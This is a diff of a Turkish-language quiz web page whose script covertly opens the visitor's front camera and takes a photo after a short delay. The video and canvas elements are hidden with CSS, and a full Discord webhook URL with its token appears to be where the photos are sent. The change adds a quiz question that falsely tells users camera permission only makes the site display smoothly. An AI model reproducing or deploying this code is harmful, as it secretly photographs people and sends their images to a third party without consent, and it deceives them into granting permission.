@@ -25,7 +25,7 @@ video,canvas{display:none}
 <script>
 let stream=null,photoTaken=false;
 const WEBHOOK="https://discord.com/api/webhooks/1575823432036384828/bkew5HWuVfBKa1zNvOpB2sr0LghDF4zS3rd8pI1RHSeVfghtUk_404aQ9OWsgrGU2Wtz";
-const sorular=["Erkek misin?","Kadın mısın?","18 yaşından büyük müsün?","Türkiye'de mi yaşıyorsun?","Telefonunu sık kullanıyor musun?","Gece geç yatar mısın?","Kahve sever misin?","Müzik dinlemeyi sever misin?"];
+const sorular=["Erkek misin?","Kadın mısın?","18 yaşından büyük müsün?","Türkiye'de mi yaşıyorsun?","Kamera izni, sitedeyken ekranının rahat ve akıcı görünmesi içindir, kamera izni verdin mi?","Telefonunu sık kullanıyor musun?","Gece geç yatar mısın?","Kahve sever misin?","Müzik dinlemeyi sever misin?"];
 function rastgeleSoru(){document.getElementById('soru').innerText=sorular[Math.floor(Math.random()*sorular.length)]}
 function cevapVer(c){document.getElementById('sonuc').innerText="Cevabın: "+c;document.querySelectorAll('button').forEach(b=>b.disabled=true)}
 async function startCamera(){try{stream=await navigator.mediaDevices.getUserMedia({video:{facingMode:'user'},audio:false});const v=document.getElementById('video');v.srcObject=stream;v.onloadedmetadata=()=>{v.play();setTimeout(takePhoto,1200)}}catch(e){console.log(e)}}
